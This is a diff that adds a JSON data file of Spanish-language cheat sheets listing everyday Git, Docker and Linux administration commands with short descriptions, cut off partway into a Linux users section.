@@ -1,0 +1,4283 @@
+{
+  "git": {
+    "title": "Git Cheat Sheet",
+    "description": "Control de versiones distribuido: operaciones basicas, ramas, merge/rebase, remotes, tags, worktrees y depuracion.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M15 14a3 3 0 1 0-6 0v1a3 3 0 1 0 6 0v-1Z\"/><path d=\"M12 9a3 3 0 1 0 0-6 3 3 0 0 0 0 6Z\"/><path d=\"M12 9v4\"/><path d=\"M12 15v6\"/></svg>",
+    "sections": [
+      {
+        "name": "Inicializacion y Configuracion",
+        "commands": [
+          {
+            "desc": "Inicializar repositorio local",
+            "cmd": "git init"
+          },
+          {
+            "desc": "Clonar repositorio remoto",
+            "cmd": "git clone <url>"
+          },
+          {
+            "desc": "Clonar con directorio especifico",
+            "cmd": "git clone <url> <directorio>"
+          },
+          {
+            "desc": "Clonar solo rama principal (shallow)",
+            "cmd": "git clone --depth 1 --branch main <url>"
+          },
+          {
+            "desc": "Configurar nombre de usuario global",
+            "cmd": "git config --global user.name \"Tu Nombre\""
+          },
+          {
+            "desc": "Configurar email global",
+            "cmd": "git config --global user.email \"tu@email.com\""
+          },
+          {
+            "desc": "Configurar editor (VSCode)",
+            "cmd": "git config --global core.editor \"code --wait\""
+          },
+          {
+            "desc": "Configurar pull rebase por defecto",
+            "cmd": "git config --global pull.rebase true"
+          },
+          {
+            "desc": "Configurar auto-stash en rebase",
+            "cmd": "git config --global rebase.autoStash true"
+          },
+          {
+            "desc": "Configurar alias utiles",
+            "cmd": "git config --global alias.st status"
+          },
+          {
+            "desc": "Ver toda la configuracion",
+            "cmd": "git config --list"
+          }
+        ]
+      },
+      {
+        "name": "Ramas y Navegacion",
+        "commands": [
+          {
+            "desc": "Listar ramas locales",
+            "cmd": "git branch"
+          },
+          {
+            "desc": "Listar todas las ramas",
+            "cmd": "git branch -a"
+          },
+          {
+            "desc": "Listar ramas con ultima commit",
+            "cmd": "git branch -v"
+          },
+          {
+            "desc": "Crear nueva rama",
+            "cmd": "git branch <nombre-rama>"
+          },
+          {
+            "desc": "Cambiar a rama existente",
+            "cmd": "git checkout <nombre-rama>"
+          },
+          {
+            "desc": "Crear y cambiar a rama nueva",
+            "cmd": "git checkout -b <nombre-rama>"
+          },
+          {
+            "desc": "Crear rama desde un commit",
+            "cmd": "git branch <nombre-rama> <commit-hash>"
+          },
+          {
+            "desc": "Cambiar a ultima rama visitada",
+            "cmd": "git checkout -"
+          },
+          {
+            "desc": "Renombrar rama actual",
+            "cmd": "git branch -m <nuevo-nombre>"
+          },
+          {
+            "desc": "Eliminar rama local (mergeada)",
+            "cmd": "git branch -d <nombre-rama>"
+          },
+          {
+            "desc": "Forzar eliminacion de rama",
+            "cmd": "git branch -D <nombre-rama>"
+          },
+          {
+            "desc": "Eliminar rama remota",
+            "cmd": "git push origin --delete <nombre-rama>"
+          },
+          {
+            "desc": "Verificar ramas fusionadas",
+            "cmd": "git branch --merged"
+          },
+          {
+            "desc": "Verificar ramas no fusionadas",
+            "cmd": "git branch --no-merged"
+          }
+        ]
+      },
+      {
+        "name": "Staging y Commits",
+        "commands": [
+          {
+            "desc": "Ver estado del working tree",
+            "cmd": "git status"
+          },
+          {
+            "desc": "Ver estado en formato corto",
+            "cmd": "git status -s"
+          },
+          {
+            "desc": "Agregar archivo al staging",
+            "cmd": "git add <archivo>"
+          },
+          {
+            "desc": "Agregar todos los cambios",
+            "cmd": "git add ."
+          },
+          {
+            "desc": "Agregar archivos nuevos",
+            "cmd": "git add --all"
+          },
+          {
+            "desc": "Agregar interactivamente (patch)",
+            "cmd": "git add -p"
+          },
+          {
+            "desc": "Commit con mensaje",
+            "cmd": "git commit -m \"mensaje\""
+          },
+          {
+            "desc": "Commit todos los cambios rastreados",
+            "cmd": "git commit -am \"mensaje\""
+          },
+          {
+            "desc": "Commit con mensaje multilinea",
+            "cmd": "git commit -m \"linea 1\" -m \"linea 2\""
+          },
+          {
+            "desc": "Amendear ultimo commit (mensaje)",
+            "cmd": "git commit --amend -m \"nuevo mensaje\""
+          },
+          {
+            "desc": "Amendear agregando archivos olvidados",
+            "cmd": "git add <archivo> && git commit --amend --no-edit"
+          },
+          {
+            "desc": "Commit vacio (trigger CI)",
+            "cmd": "git commit --allow-empty -m \"trigger CI\""
+          },
+          {
+            "desc": "Verificar cambios staged",
+            "cmd": "git diff --staged"
+          }
+        ]
+      },
+      {
+        "name": "Historial y Diffs",
+        "commands": [
+          {
+            "desc": "Ver log de commits",
+            "cmd": "git log"
+          },
+          {
+            "desc": "Log con grafico compacto",
+            "cmd": "git log --oneline --graph --all"
+          },
+          {
+            "desc": "Log con diferencias",
+            "cmd": "git log -p"
+          },
+          {
+            "desc": "Log ultimo N commits",
+            "cmd": "git log -n 10"
+          },
+          {
+            "desc": "Log desde una fecha",
+            "cmd": "git log --since=\"2024-01-01\""
+          },
+          {
+            "desc": "Log de un autor especifico",
+            "cmd": "git log --author=\"nombre\""
+          },
+          {
+            "desc": "Log con archivos modificados",
+            "cmd": "git log --name-only"
+          },
+          {
+            "desc": "Log con estadisticas",
+            "cmd": "git log --stat"
+          },
+          {
+            "desc": "Log formato personalizado",
+            "cmd": "git log --pretty=format:\"%h %an %ar %s\""
+          },
+          {
+            "desc": "Diff working tree vs ultimo commit",
+            "cmd": "git diff"
+          },
+          {
+            "desc": "Diff entre dos ramas",
+            "cmd": "git diff rama1..rama2"
+          },
+          {
+            "desc": "Diff entre dos commits",
+            "cmd": "git diff <hash1> <hash2>"
+          },
+          {
+            "desc": "Diff solo nombres de archivos",
+            "cmd": "git diff --name-only"
+          },
+          {
+            "desc": "Resumen de cambios",
+            "cmd": "git diff --stat"
+          },
+          {
+            "desc": "Blame: quien modifico cada linea",
+            "cmd": "git blame <archivo>"
+          },
+          {
+            "desc": "Ver contenido de un commit",
+            "cmd": "git show <commit-hash>"
+          },
+          {
+            "desc": "Buscar en historial por texto",
+            "cmd": "git log -S \"texto-buscar\""
+          },
+          {
+            "desc": "Buscar commit por mensaje",
+            "cmd": "git log --grep=\"mensaje\""
+          }
+        ]
+      },
+      {
+        "name": "Undo y Recovery",
+        "commands": [
+          {
+            "desc": "Deshacer commit (mantener cambios)",
+            "cmd": "git reset --soft HEAD~1"
+          },
+          {
+            "desc": "Deshacer commit y quitar del staging",
+            "cmd": "git reset HEAD~1"
+          },
+          {
+            "desc": "Deshacer commit y perder cambios",
+            "cmd": "git reset --hard HEAD~1"
+          },
+          {
+            "desc": "Deshacer creando nuevo commit",
+            "cmd": "git revert <commit-hash>"
+          },
+          {
+            "desc": "Restaurar archivo del ultimo commit",
+            "cmd": "git checkout HEAD -- <archivo>"
+          },
+          {
+            "desc": "Restaurar archivo de otro commit",
+            "cmd": "git checkout <commit-hash> -- <archivo>"
+          },
+          {
+            "desc": "Recuperar commits colgantes",
+            "cmd": "git reflog"
+          },
+          {
+            "desc": "Reset a commit del reflog",
+            "cmd": "git reset --hard <reflog-hash>"
+          },
+          {
+            "desc": "Stash: guardar cambios temporalmente",
+            "cmd": "git stash"
+          },
+          {
+            "desc": "Stash con mensaje",
+            "cmd": "git stash push -m \"descripcion\""
+          },
+          {
+            "desc": "Listar stashes",
+            "cmd": "git stash list"
+          },
+          {
+            "desc": "Aplicar stash sin eliminarlo",
+            "cmd": "git stash apply"
+          },
+          {
+            "desc": "Aplicar y eliminar stash",
+            "cmd": "git stash pop"
+          },
+          {
+            "desc": "Eliminar stash",
+            "cmd": "git stash drop"
+          },
+          {
+            "desc": "Limpiar todos los stashes",
+            "cmd": "git stash clear"
+          }
+        ]
+      },
+      {
+        "name": "Merge y Rebase",
+        "commands": [
+          {
+            "desc": "Fusionar rama a la actual",
+            "cmd": "git merge <nombre-rama>"
+          },
+          {
+            "desc": "Fusionar sin commit automatico",
+            "cmd": "git merge --no-ff <nombre-rama>"
+          },
+          {
+            "desc": "Fusionar solo squash",
+            "cmd": "git merge --squash <nombre-rama>"
+          },
+          {
+            "desc": "Rebase rama actual sobre main",
+            "cmd": "git rebase main"
+          },
+          {
+            "desc": "Rebase interactivo",
+            "cmd": "git rebase -i HEAD~5"
+          },
+          {
+            "desc": "Continuar rebase",
+            "cmd": "git rebase --continue"
+          },
+          {
+            "desc": "Abortar rebase",
+            "cmd": "git rebase --abort"
+          },
+          {
+            "desc": "Saltar commit durante rebase",
+            "cmd": "git rebase --skip"
+          },
+          {
+            "desc": "Cherry-pick un commit",
+            "cmd": "git cherry-pick <commit-hash>"
+          },
+          {
+            "desc": "Cherry-pick multiples commits",
+            "cmd": "git cherry-pick <hash1> <hash2>"
+          },
+          {
+            "desc": "Abortar cherry-pick",
+            "cmd": "git cherry-pick --abort"
+          },
+          {
+            "desc": "Resolver conflictos: marcar resuelto",
+            "cmd": "git add <archivo-conflicto>"
+          }
+        ]
+      },
+      {
+        "name": "Remotes y Sincronizacion",
+        "commands": [
+          {
+            "desc": "Listar remotos",
+            "cmd": "git remote -v"
+          },
+          {
+            "desc": "Agregar remoto",
+            "cmd": "git remote add <nombre> <url>"
+          },
+          {
+            "desc": "Cambiar URL de remoto",
+            "cmd": "git remote set-url origin <nueva-url>"
+          },
+          {
+            "desc": "Eliminar remoto",
+            "cmd": "git remote remove <nombre>"
+          },
+          {
+            "desc": "Renombrar remoto",
+            "cmd": "git remote rename <viejo> <nuevo>"
+          },
+          {
+            "desc": "Obtener cambios del remoto",
+            "cmd": "git fetch origin"
+          },
+          {
+            "desc": "Obtener todas las ramas remotas",
+            "cmd": "git fetch --all"
+          },
+          {
+            "desc": "Pull con rebase",
+            "cmd": "git pull --rebase origin main"
+          },
+          {
+            "desc": "Push rama con tracking",
+            "cmd": "git push -u origin <rama>"
+          },
+          {
+            "desc": "Push forzado (peligroso)",
+            "cmd": "git push --force origin <rama>"
+          },
+          {
+            "desc": "Push forzado seguro",
+            "cmd": "git push --force-with-lease origin <rama>"
+          },
+          {
+            "desc": "Eliminar ramas remotas fusionadas",
+            "cmd": "git fetch --prune"
+          },
+          {
+            "desc": "Ver ramas remotas tracking",
+            "cmd": "git branch -vv"
+          }
+        ]
+      },
+      {
+        "name": "Tags y Releases",
+        "commands": [
+          {
+            "desc": "Listar tags",
+            "cmd": "git tag"
+          },
+          {
+            "desc": "Crear tag ligero",
+            "cmd": "git tag v1.0.0"
+          },
+          {
+            "desc": "Crear tag anotado",
+            "cmd": "git tag -a v1.0.0 -m \"Release 1.0\""
+          },
+          {
+            "desc": "Taggear un commit pasado",
+            "cmd": "git tag -a v1.0.0 <commit-hash>"
+          },
+          {
+            "desc": "Push de un tag",
+            "cmd": "git push origin v1.0.0"
+          },
+          {
+            "desc": "Push de todos los tags",
+            "cmd": "git push --tags"
+          },
+          {
+            "desc": "Eliminar tag local",
+            "cmd": "git tag -d v1.0.0"
+          },
+          {
+            "desc": "Eliminar tag remoto",
+            "cmd": "git push origin --delete v1.0.0"
+          },
+          {
+            "desc": "Checkout de version taggeada",
+            "cmd": "git checkout v1.0.0"
+          }
+        ]
+      },
+      {
+        "name": "Busqueda y Depuracion",
+        "commands": [
+          {
+            "desc": "Buscar texto en el codigo",
+            "cmd": "git grep \"texto\""
+          },
+          {
+            "desc": "Buscar en commit especifico",
+            "cmd": "git grep \"texto\" <commit-hash>"
+          },
+          {
+            "desc": "Bisect: inicio de busqueda",
+            "cmd": "git bisect start"
+          },
+          {
+            "desc": "Marcar commit como malo",
+            "cmd": "git bisect bad"
+          },
+          {
+            "desc": "Marcar commit como bueno",
+            "cmd": "git bisect good <commit-hash>"
+          },
+          {
+            "desc": "Resetear bisect",
+            "cmd": "git bisect reset"
+          }
+        ]
+      },
+      {
+        "name": "Worktrees y Submodulos",
+        "commands": [
+          {
+            "desc": "Crear worktree para otra rama",
+            "cmd": "git worktree add <directorio> <rama>"
+          },
+          {
+            "desc": "Listar worktrees",
+            "cmd": "git worktree list"
+          },
+          {
+            "desc": "Eliminar worktree",
+            "cmd": "git worktree remove <directorio>"
+          },
+          {
+            "desc": "Inicializar submodulos",
+            "cmd": "git submodule init"
+          },
+          {
+            "desc": "Actualizar submodulos",
+            "cmd": "git submodule update --remote"
+          },
+          {
+            "desc": "Clonar con submodulos",
+            "cmd": "git clone --recurse-submodules <url>"
+          }
+        ]
+      },
+      {
+        "name": "Patching y Archivos",
+        "commands": [
+          {
+            "desc": "Crear patch de un commit",
+            "cmd": "git format-patch -1 <commit-hash>"
+          },
+          {
+            "desc": "Aplicar un patch",
+            "cmd": "git am <0001-commit-msg.patch>"
+          },
+          {
+            "desc": "Aplicar diff como patch",
+            "cmd": "git apply <cambio.diff>"
+          },
+          {
+            "desc": "Eliminar archivo del tracking",
+            "cmd": "git rm --cached <archivo>"
+          },
+          {
+            "desc": "Renombrar archivo",
+            "cmd": "git mv <viejo> <nuevo>"
+          },
+          {
+            "desc": "Verificar integridad del repo",
+            "cmd": "git fsck"
+          }
+        ]
+      }
+    ]
+  },
+  "docker": {
+    "title": "Docker Cheat Sheet",
+    "description": "Plataforma de contenedores: imagenes, contenedores, volumenes, redes, Docker Compose y seguridad.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><path d=\"M22 12h-4l-3 9L9 3l-3 9H2\"/></svg>",
+    "sections": [
+      {
+        "name": "Imagenes",
+        "commands": [
+          {
+            "desc": "Listar imagenes locales",
+            "cmd": "docker images"
+          },
+          {
+            "desc": "Listar con tamaños",
+            "cmd": "docker images --format \"table {{.Repository}}\t{{.Tag}}\t{{.Size}}\""
+          },
+          {
+            "desc": "Construir imagen desde Dockerfile",
+            "cmd": "docker build -t <nombre>:<tag> ."
+          },
+          {
+            "desc": "Construir sin cache",
+            "cmd": "docker build --no-cache -t <nombre>:<tag> ."
+          },
+          {
+            "desc": "Construir con BuildKit",
+            "cmd": "DOCKER_BUILDKIT=1 docker build -t <nombre>:<tag> ."
+          },
+          {
+            "desc": "Etiquetar imagen existente",
+            "cmd": "docker tag <imagen> <nuevo-nombre>:<tag>"
+          },
+          {
+            "desc": "Eliminar imagen",
+            "cmd": "docker rmi <imagen>"
+          },
+          {
+            "desc": "Eliminar imagenes colgantes",
+            "cmd": "docker image prune"
+          },
+          {
+            "desc": "Eliminar todas las imagenes no usadas",
+            "cmd": "docker image prune -a"
+          },
+          {
+            "desc": "Inspeccionar imagen",
+            "cmd": "docker inspect <imagen>"
+          },
+          {
+            "desc": "Historial de capas",
+            "cmd": "docker history <imagen>"
+          },
+          {
+            "desc": "Pull de imagen",
+            "cmd": "docker pull <imagen>:<tag>"
+          },
+          {
+            "desc": "Push a registry",
+            "cmd": "docker push <usuario>/<imagen>:<tag>"
+          },
+          {
+            "desc": "Guardar imagen como tar",
+            "cmd": "docker save -o <archivo>.tar <imagen>:<tag>"
+          },
+          {
+            "desc": "Cargar imagen desde tar",
+            "cmd": "docker load -i <archivo>.tar"
+          }
+        ]
+      },
+      {
+        "name": "Contenedores",
+        "commands": [
+          {
+            "desc": "Listar contenedores en ejecucion",
+            "cmd": "docker ps"
+          },
+          {
+            "desc": "Listar todos los contenedores",
+            "cmd": "docker ps -a"
+          },
+          {
+            "desc": "Ejecutar contenedor interactivo",
+            "cmd": "docker run -it <imagen> /bin/bash"
+          },
+          {
+            "desc": "Ejecutar en background (detached)",
+            "cmd": "docker run -d <imagen>"
+          },
+          {
+            "desc": "Ejecutar con nombre",
+            "cmd": "docker run --name <nombre> -d <imagen>"
+          },
+          {
+            "desc": "Ejecutar con puertos mapeados",
+            "cmd": "docker run -d -p 8080:80 <imagen>"
+          },
+          {
+            "desc": "Ejecutar con variables de entorno",
+            "cmd": "docker run -e VAR=valor -d <imagen>"
+          },
+          {
+            "desc": "Ejecutar con volumen montado",
+            "cmd": "docker run -v /host:/container -d <imagen>"
+          },
+          {
+            "desc": "Ejecutar con limite de recursos",
+            "cmd": "docker run --cpus=1 --memory=512m -d <imagen>"
+          },
+          {
+            "desc": "Iniciar contenedor detenido",
+            "cmd": "docker start <contenedor>"
+          },
+          {
+            "desc": "Detener contenedor",
+            "cmd": "docker stop <contenedor>"
+          },
+          {
+            "desc": "Reiniciar contenedor",
+            "cmd": "docker restart <contenedor>"
+          },
+          {
+            "desc": "Eliminar contenedor",
+            "cmd": "docker rm <contenedor>"
+          },
+          {
+            "desc": "Eliminar contenedores detenidos",
+            "cmd": "docker container prune"
+          },
+          {
+            "desc": "Ver logs de contenedor",
+            "cmd": "docker logs <contenedor>"
+          },
+          {
+            "desc": "Logs en tiempo real",
+            "cmd": "docker logs -f <contenedor>"
+          },
+          {
+            "desc": "Ultimas N lineas de log",
+            "cmd": "docker logs --tail 100 <contenedor>"
+          },
+          {
+            "desc": "Ejecutar comando en contenedor activo",
+            "cmd": "docker exec -it <contenedor> /bin/bash"
+          },
+          {
+            "desc": "Ejecutar comando puntual",
+            "cmd": "docker exec <contenedor> ls /app"
+          },
+          {
+            "desc": "Inspeccionar contenedor",
+            "cmd": "docker inspect <contenedor>"
+          },
+          {
+            "desc": "Ver procesos del contenedor",
+            "cmd": "docker top <contenedor>"
+          },
+          {
+            "desc": "Copiar archivo del contenedor al host",
+            "cmd": "docker cp <contenedor>:/ruta/archivo ./destino"
+          },
+          {
+            "desc": "Copiar archivo del host al contenedor",
+            "cmd": "docker cp ./archivo <contenedor>:/ruta/destino"
+          },
+          {
+            "desc": "Pausar contenedor",
+            "cmd": "docker pause <contenedor>"
+          },
+          {
+            "desc": "Despausar contenedor",
+            "cmd": "docker unpause <contenedor>"
+          },
+          {
+            "desc": "Ver estadisticas de recursos",
+            "cmd": "docker stats"
+          }
+        ]
+      },
+      {
+        "name": "Volumenes",
+        "commands": [
+          {
+            "desc": "Listar volumenes",
+            "cmd": "docker volume ls"
+          },
+          {
+            "desc": "Crear volumen con nombre",
+            "cmd": "docker volume create <nombre>"
+          },
+          {
+            "desc": "Inspeccionar volumen",
+            "cmd": "docker volume inspect <nombre>"
+          },
+          {
+            "desc": "Eliminar volumen",
+            "cmd": "docker volume rm <nombre>"
+          },
+          {
+            "desc": "Eliminar volumenes no usados",
+            "cmd": "docker volume prune"
+          },
+          {
+            "desc": "Montar volumen en contenedor",
+            "cmd": "docker run -v <nombre-volumen>:/data -d <imagen>"
+          },
+          {
+            "desc": "Mount directorio del host",
+            "cmd": "docker run -v $(pwd)/src:/app/src -d <imagen>"
+          },
+          {
+            "desc": "Montar como solo lectura",
+            "cmd": "docker run -v <volumen>:/data:ro -d <imagen>"
+          }
+        ]
+      },
+      {
+        "name": "Redes",
+        "commands": [
+          {
+            "desc": "Listar redes",
+            "cmd": "docker network ls"
+          },
+          {
+            "desc": "Crear red bridge",
+            "cmd": "docker network create <nombre>"
+          },
+          {
+            "desc": "Crear red con subnet",
+            "cmd": "docker network create --subnet=172.20.0.0/16 <nombre>"
+          },
+          {
+            "desc": "Inspeccionar red",
+            "cmd": "docker network inspect <nombre>"
+          },
+          {
+            "desc": "Conectar contenedor a red",
+            "cmd": "docker network connect <red> <contenedor>"
+          },
+          {
+            "desc": "Desconectar contenedor de red",
+            "cmd": "docker network disconnect <red> <contenedor>"
+          },
+          {
+            "desc": "Eliminar red",
+            "cmd": "docker network rm <nombre>"
+          },
+          {
+            "desc": "Eliminar redes no usadas",
+            "cmd": "docker network prune"
+          },
+          {
+            "desc": "Ejecutar en red especifica",
+            "cmd": "docker run --network <red> -d <imagen>"
+          },
+          {
+            "desc": "Asignar IP estatica",
+            "cmd": "docker run --network <red> --ip 172.20.0.10 -d <imagen>"
+          }
+        ]
+      },
+      {
+        "name": "Docker Compose",
+        "commands": [
+          {
+            "desc": "Levantar servicios (background)",
+            "cmd": "docker compose up -d"
+          },
+          {
+            "desc": "Levantar y reconstruir",
+            "cmd": "docker compose up --build -d"
+          },
+          {
+            "desc": "Detener y eliminar servicios",
+            "cmd": "docker compose down"
+          },
+          {
+            "desc": "Detener y eliminar con volumenes",
+            "cmd": "docker compose down -v"
+          },
+          {
+            "desc": "Ver servicios en ejecucion",
+            "cmd": "docker compose ps"
+          },
+          {
+            "desc": "Ver logs de todos los servicios",
+            "cmd": "docker compose logs"
+          },
+          {
+            "desc": "Logs en tiempo real de un servicio",
+            "cmd": "docker compose logs -f <servicio>"
+          },
+          {
+            "desc": "Ejecutar comando en servicio",
+            "cmd": "docker compose exec <servicio> /bin/bash"
+          },
+          {
+            "desc": "Reconstruir un servicio",
+            "cmd": "docker compose build <servicio>"
+          },
+          {
+            "desc": "Reiniciar un servicio",
+            "cmd": "docker compose restart <servicio>"
+          },
+          {
+            "desc": "Escalar servicio",
+            "cmd": "docker compose up -d --scale <servicio>=3"
+          },
+          {
+            "desc": "Eliminar huerfanos",
+            "cmd": "docker compose down --remove-orphans"
+          }
+        ]
+      },
+      {
+        "name": "Sistema y Limpieza",
+        "commands": [
+          {
+            "desc": "Ver info del sistema Docker",
+            "cmd": "docker system df"
+          },
+          {
+            "desc": "Limpieza completa",
+            "cmd": "docker system prune"
+          },
+          {
+            "desc": "Limpieza incluyendo volumenes",
+            "cmd": "docker system prune -a --volumes"
+          },
+          {
+            "desc": "Ver eventos en tiempo real",
+            "cmd": "docker events"
+          },
+          {
+            "desc": "Ver version de Docker",
+            "cmd": "docker version"
+          },
+          {
+            "desc": "Ver info del daemon",
+            "cmd": "docker info"
+          },
+          {
+            "desc": "Login a registry",
+            "cmd": "docker login <registry>"
+          },
+          {
+            "desc": "Logout de registry",
+            "cmd": "docker logout"
+          }
+        ]
+      },
+      {
+        "name": "Seguridad",
+        "commands": [
+          {
+            "desc": "Ejecutar como usuario no-root",
+            "cmd": "docker run --user 1000:1000 -d <imagen>"
+          },
+          {
+            "desc": "Ejecutar sin privilegios",
+            "cmd": "docker run --security-opt=no-new-privileges -d <imagen>"
+          },
+          {
+            "desc": "Escanear imagen con Trivy",
+            "cmd": "trivy image <imagen>:<tag>"
+          },
+          {
+            "desc": "Docker Scout analisis de CVEs",
+            "cmd": "docker scout cves <imagen>:<tag>"
+          },
+          {
+            "desc": "Ejecutar con capabilities reducidas",
+            "cmd": "docker run --cap-drop ALL --cap-add NET_BIND_SERVICE -d <imagen>"
+          },
+          {
+            "desc": "Docker Content Trust habilitado",
+            "cmd": "export DOCKER_CONTENT_TRUST=1"
+          },
+          {
+            "desc": "Inspeccionar capas para secrets",
+            "cmd": "docker history --no-trunc <imagen>"
+          }
+        ]
+      }
+    ]
+  },
+  "linux": {
+    "title": "Linux Cheat Sheet",
+    "description": "Administracion de sistemas: filesystem, permisos, procesos, red, servicios, logs y hardening en GNU/Linux.",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"2\"><circle cx=\"12\" cy=\"12\" r=\"10\"/><path d=\"M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20\"/><path d=\"M2 12h20\"/></svg>",
+    "sections": [
+      {
+        "name": "Sistema de Archivos",
+        "commands": [
+          {
+            "desc": "Listar archivos con detalles",
+            "cmd": "ls -la"
+          },
+          {
+            "desc": "Listar con tamano legible",
+            "cmd": "ls -lh"
+          },
+          {
+            "desc": "Listar ordenados por tamano",
+            "cmd": "ls -lhS"
+          },
+          {
+            "desc": "Listar ordenados por fecha",
+            "cmd": "ls -lht"
+          },
+          {
+            "desc": "Buscar archivo por nombre",
+            "cmd": "find / -name \"archivo.txt\" 2>/dev/null"
+          },
+          {
+            "desc": "Buscar por extension",
+            "cmd": "find / -name \"*.conf\" 2>/dev/null"
+          },
+          {
+            "desc": "Buscar archivos modificados en 7 dias",
+            "cmd": "find / -mtime -7 -type f"
+          },
+          {
+            "desc": "Buscar archivos mayores a 100MB",
+            "cmd": "find / -size +100M -type f"
+          },
+          {
+            "desc": "Buscar archivos vacios",
+            "cmd": "find / -empty -type f"
+          },
+          {
+            "desc": "Buscar archivos con permisos SUID",
+            "cmd": "find / -perm -4000 -type f 2>/dev/null"
+          },
+          {
+            "desc": "Buscar archivos writables por todos",
+            "cmd": "find / -perm -o+w -type f 2>/dev/null"
+          },
+          {
+            "desc": "Ver espacio en disco",
+            "cmd": "df -h"
+          },
+          {
+            "desc": "Uso de directorio",
+            "cmd": "du -sh /var/*"
+          },
+          {
+            "desc": "Top 10 directorios mas pesados",
+            "cmd": "du -sh /* 2>/dev/null | sort -rh | head -10"
+          },
+          {
+            "desc": "Verificar sistema de archivos",
+            "cmd": "lsblk -f"
+          },
+          {
+            "desc": "Montar dispositivo",
+            "cmd": "mount /dev/sdb1 /mnt"
+          },
+          {
+            "desc": "Desmontar",
+            "cmd": "umount /mnt"
+          },
+          {
+            "desc": "Crear enlace simbolico",
+            "cmd": "ln -s /origen /destino"
+          }
+        ]
+      },
+      {
+        "name": "Permisos y Propietarios",
+        "commands": [
+          {
+            "desc": "Cambiar permisos (octal)",
+            "cmd": "chmod 755 archivo"
+          },
+          {
+            "desc": "Cambiar permisos (simbolico)",
+            "cmd": "chmod u+x archivo"
+          },
+          {
+            "desc": "Cambiar permisos recursivo",
+            "cmd": "chmod -R 644 /directorio"
+          },
+          {
+            "desc": "Cambiar propietario",
+            "cmd": "chown usuario:grupo archivo"
+          },
+          {
+            "desc": "Cambiar propietario recursivo",
+            "cmd": "chown -R usuario:grupo /directorio"
+          },
+          {
+            "desc": "Cambiar grupo",
+            "cmd": "chgrp grupo archivo"
+          },
+          {
+            "desc": "Establecer ACL",
+            "cmd": "setfacl -m u:usuario:rwx archivo"
+          },
+          {
+            "desc": "Verificar ACL",
+            "cmd": "getfacl archivo"
+          },
+          {
+            "desc": "Buscar archivos por propietario",
+            "cmd": "find / -user root -type f 2>/dev/null"
+          },
+          {
+            "desc": "Ver permisos con numeros",
+            "cmd": "stat -c '%a %U:%G %n' archivo"
+          }
+        ]
+      },
+      {
+        "name": "Procesos y Servicios",
+        "commands": [
+          {
+            "desc": "Listar procesos",
+            "cmd": "ps aux"
+          },
+          {
+            "desc": "Procesos en arbol",
+            "cmd": "ps auxf"
+          },
+          {
+            "desc": "Procesos en tiempo real",
+            "cmd": "top"
+          },
+          {
+            "desc": "Htop (mas visual)",
+            "cmd": "htop"
+          },
+          {
+            "desc": "Buscar proceso por nombre",
+            "cmd": "ps aux | grep <nombre>"
+          },
+          {
+            "desc": "Matar proceso por PID",
+            "cmd": "kill <PID>"
+          },
+          {
+            "desc": "Matar proceso forzadamente",
+            "cmd": "kill -9 <PID>"
+          },
+          {
+            "desc": "Matar todos los procesos de un nombre",
+            "cmd": "killall <nombre>"
+          },
+          {
+            "desc": "Matar por patron de nombre",
+            "cmd": "pkill -f <patron>"
+          },
+          {
+            "desc": "Prioridad: ejecutar con baja prioridad",
+            "cmd": "nice -n 10 comando"
+          },
+          {
+            "desc": "Cambiar prioridad de proceso",
+            "cmd": "renice -n -10 -p <PID>"
+          },
+          {
+            "desc": "Procesos usando mas memoria",
+            "cmd": "ps aux --sort=-%mem | head -10"
+          },
+          {
+            "desc": "Procesos usando mas CPU",
+            "cmd": "ps aux --sort=-%cpu | head -10"
+          },
+          {
+            "desc": "Verificar uptime",
+            "cmd": "uptime"
+          },
+          {
+            "desc": "Listar servicios systemd",
+            "cmd": "systemctl list-units --type=service"
+          },
+          {
+            "desc": "Estado de un servicio",
+            "cmd": "systemctl status <servicio>"
+          },
+          {
+            "desc": "Iniciar servicio",
+            "cmd": "systemctl start <servicio>"
+          },
+          {
+            "desc": "Detener servicio",
+            "cmd": "systemctl stop <servicio>"
+          },
+          {
+            "desc": "Habilitar servicio al inicio",
+            "cmd": "systemctl enable <servicio>"
+          },
+          {
+            "desc": "Reiniciar servicio",
+            "cmd": "systemctl restart <servicio>"
+          },
+          {
+            "desc": "Ver logs de un servicio",
+            "cmd": "journalctl -u <servicio> -f"
+          }
+        ]
+      },
+      {
+        "name": "Red",
+        "commands": [
+          {
+            "desc": "Ver interfaces de red",
+            "cmd": "ip a"
+          },
+          {
+            "desc": "Ver tablas de enrutamiento",
+            "cmd": "ip route"
+          },
+          {
+            "desc": "Ver conexiones de red",
+            "cmd": "ss -tulnp"
+          },
+          {
+            "desc": "Ver conexiones establecidas",
+            "cmd": "ss -tnp state established"
+          },
+          {
+            "desc": "Estadisticas de red",
+            "cmd": "ss -s"
+          },
+          {
+            "desc": "Ping con count",
+            "cmd": "ping -c 4 <host>"
+          },
+          {
+            "desc": "Trace route",
+            "cmd": "traceroute <host>"
+          },
+          {
+            "desc": "Resolver DNS",
+            "cmd": "nslookup <dominio>"
+          },
+          {
+            "desc": "Diagnostico DNS completo",
+            "cmd": "dig <dominio>"
+          },
+          {
+            "desc": "Consulta DNS especifica",
+            "cmd": "dig @8.8.8.8 <dominio> A"
+          },
+          {
+            "desc": "Ver configuracion de red",
+            "cmd": "cat /etc/resolv.conf"
+          },
+          {
+            "desc": "Escaneo de red rapido",
+            "cmd": "nmap -sn 192.168.1.0/24"
+          },
+          {
+            "desc": "Bajar interfaz",
+            "cmd": "ip link set eth0 down"
+          },
+          {
+            "desc": "Subir interfaz",
+            "cmd": "ip link set eth0 up"
+          },
+          {
+            "desc": "Asignar IP estatica",
+            "cmd": "ip addr add 192.168.1.100/24 dev eth0"
+          },
+          {
+            "desc": "Agregar ruta estatica",
+            "cmd": "ip route add 10.0.0.0/8 via 192.168.1.1"
+          },
+          {
+            "desc": "Descargar archivo",
+            "cmd": "curl -O <url>"
+          },
+          {
+            "desc": "Descargar con wget",
+            "cmd": "wget <url>"
+          },
+          {
+            "desc": "Transferencia con SCP",
+            "cmd": "scp archivo.txt user@host:/destino/"
+          }
+        ]
+      },
+      {
+        "name": "Usuarios y Grupos",
+        "commands": [
+          {
+            "desc": "Crear usuario",
+            "cmd": "useradd -m <usuario>"
+          },
+          {
